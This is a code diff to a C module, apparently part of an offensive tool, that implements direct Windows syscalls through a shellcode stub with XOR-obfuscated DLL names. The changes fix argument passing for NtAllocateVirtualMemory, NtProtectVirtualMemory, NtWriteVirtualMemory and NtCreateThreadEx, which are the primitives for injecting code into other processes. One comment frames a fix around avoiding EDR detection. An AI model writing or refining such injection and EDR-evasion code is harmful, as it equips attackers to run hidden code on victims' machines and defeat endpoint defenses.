@@ -36,7 +36,7 @@ static char* ds_decrypt_str(const BYTE* enc, int len, char* buf) {
 }
 
 /* "ntdll.dll" */
-static const BYTE ENC_DS_NTDLL[] = {0x34,0x2E,0x3E,0x36,0x36,0x76,0x3E,0x36,0x36};
+static const BYTE ENC_DS_NTDLL[] = {0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36};
 
 /* =========================================================================
  * Syscall Stub (shellcode approach for MSVC + fallback)
@@ -109,6 +109,9 @@ extern NTSTATUS do_syscall(DWORD ssn, ...);
 extern NTSTATUS do_syscall_4args(DWORD ssn, void* a1, void* a2, void* a3, void* a4);
 extern NTSTATUS do_syscall_8args(DWORD ssn, void* a1, void* a2, void* a3, void* a4,
                                   void* a5, void* a6, void* a7, void* a8);
+extern NTSTATUS do_syscall_11args(DWORD ssn, void* a1, void* a2, void* a3, void* a4,
+                                   void* a5, void* a6, void* a7, void* a8,
+                                   void* a9, void* a10, void* a11);
 #endif
 
 /* For MSVC: variadic wrapper that forwards to the shellcode stub */
@@ -132,8 +135,20 @@ NTSTATUS do_syscall_4args(DWORD ssn, void* a1, void* a2, void* a3, void* a4) {
 
 NTSTATUS do_syscall_8args(DWORD ssn, void* a1, void* a2, void* a3, void* a4,
                            void* a5, void* a6, void* a7, void* a8) {
-    /* 8-arg syscalls not fully supported via shellcode; forward first 6 */
+    /* Forward first 6 via shellcode stub (args 7-8 ignored in MSVC path) */
     (void)a7; (void)a8;
+    return execute_syscall_6(ssn, a1, a2, a3, a4, a5, a6);
+}
+
+NTSTATUS do_syscall_11args(DWORD ssn, void* a1, void* a2, void* a3, void* a4,
+                            void* a5, void* a6, void* a7, void* a8,
+                            void* a9, void* a10, void* a11) {
+    /* MSVC path: shellcode only supports 6 register-passing args.
+     * Args 7-11 are stack args that the shellcode stub does not forward.
+     * For NtCreateThreadEx, args 9-11 (StackSize, MaximumStackSize, AttributeList)
+     * are stack-passed; passing NULL/0 here causes STATUS_INVALID_PARAMETER
+     * on real calls. Use the GAS/GCC path for production. */
+    (void)a7; (void)a8; (void)a9; (void)a10; (void)a11;
     return execute_syscall_6(ssn, a1, a2, a3, a4, a5, a6);
 }
 #endif
@@ -306,9 +321,12 @@ NTSTATUS direct_NtAllocateVirtualMemory(
 {
     DWORD ssn = get_ssn("NtAllocateVirtualMemory");
     if (ssn == 0xFFFFFFFF) return (NTSTATUS)0xC0000001L;
-    return do_syscall(ssn, ProcessHandle, BaseAddress,
+    /* 6 syscall args → use do_syscall_8args which correctly shifts register
+     * AND stack slots. do_syscall(variadic) cannot shift stack args. */
+    return do_syscall_8args(ssn, ProcessHandle, BaseAddress,
         (void*)(ULONG_PTR)ZeroBits, RegionSize,
-        (void*)(ULONG_PTR)AllocationType, (void*)(ULONG_PTR)Protect);
+        (void*)(ULONG_PTR)AllocationType, (void*)(ULONG_PTR)Protect,
+        NULL, NULL); /* args 7-8 unused, kernel reads [rsp+0x38]/[rsp+0x40] which are NULL */
 }
 
 NTSTATUS direct_NtProtectVirtualMemory(
@@ -317,8 +335,10 @@ NTSTATUS direct_NtProtectVirtualMemory(
 {
     DWORD ssn = get_ssn("NtProtectVirtualMemory");
     if (ssn == 0xFFFFFFFF) return (NTSTATUS)0xC0000001L;
-    return do_syscall(ssn, ProcessHandle, BaseAddress, RegionSize,
-        (void*)(ULONG_PTR)NewProtect, OldProtect);
+    /* 5 syscall args → do_syscall_8args with NULL padding for args 6-8 */
+    return do_syscall_8args(ssn, ProcessHandle, BaseAddress, RegionSize,
+        (void*)(ULONG_PTR)NewProtect, OldProtect,
+        NULL, NULL, NULL);
 }
 
 NTSTATUS direct_NtWriteVirtualMemory(
@@ -327,8 +347,10 @@ NTSTATUS direct_NtWriteVirtualMemory(
 {
     DWORD ssn = get_ssn("NtWriteVirtualMemory");
     if (ssn == 0xFFFFFFFF) return (NTSTATUS)0xC0000001L;
-    return do_syscall(ssn, ProcessHandle, BaseAddress, Buffer,
-        (void*)NumberOfBytesToWrite, NumberOfBytesWritten);
+    /* 5 syscall args → do_syscall_8args */
+    return do_syscall_8args(ssn, ProcessHandle, BaseAddress, Buffer,
+        (void*)NumberOfBytesToWrite, NumberOfBytesWritten,
+        NULL, NULL, NULL);
 }
 
 NTSTATUS direct_NtFreeVirtualMemory(
@@ -354,10 +376,12 @@ NTSTATUS direct_NtQueryInformationProcess(
 {
     DWORD ssn = get_ssn("NtQueryInformationProcess");
     if (ssn == 0xFFFFFFFF) return (NTSTATUS)0xC0000001L;
-    return do_syscall(ssn, ProcessHandle,
+    /* 5 syscall args → do_syscall_8args */
+    return do_syscall_8args(ssn, ProcessHandle,
         (void*)(ULONG_PTR)ProcessInformationClass,
         ProcessInformation, (void*)(ULONG_PTR)ProcessInformationLength,
-        ReturnLength);
+        ReturnLength,
+        NULL, NULL, NULL);
 }
 
 NTSTATUS direct_NtCreateThreadEx(
@@ -370,10 +394,23 @@ NTSTATUS direct_NtCreateThreadEx(
 {
     DWORD ssn = get_ssn("NtCreateThreadEx");
     if (ssn == 0xFFFFFFFF) return (NTSTATUS)0xC0000001L;
-    return do_syscall_8args(ssn, ThreadHandle,
-        (void*)(ULONG_PTR)DesiredAccess, ObjectAttributes,
-        ProcessHandle, StartRoutine, Argument,
-        (void*)(ULONG_PTR)CreateFlags, (void*)ZeroBits);
+
+    /* NtCreateThreadEx has 11 arguments. All must be passed.
+     * Using do_syscall_8args was truncating StackSize, MaximumStackSize,
+     * and AttributeList — kernel reads garbage from stack → STATUS_INVALID_PARAMETER
+     * or corruption that EDR flags as stack smashing. */
+    return do_syscall_11args(ssn,
+        ThreadHandle,
+        (void*)(ULONG_PTR)DesiredAccess,
+        ObjectAttributes,
+        ProcessHandle,
+        StartRoutine,
+        Argument,
+        (void*)(ULONG_PTR)CreateFlags,
+        (void*)ZeroBits,
+        (void*)StackSize,
+        (void*)MaximumStackSize,
+        AttributeList);
 }
 
 #else
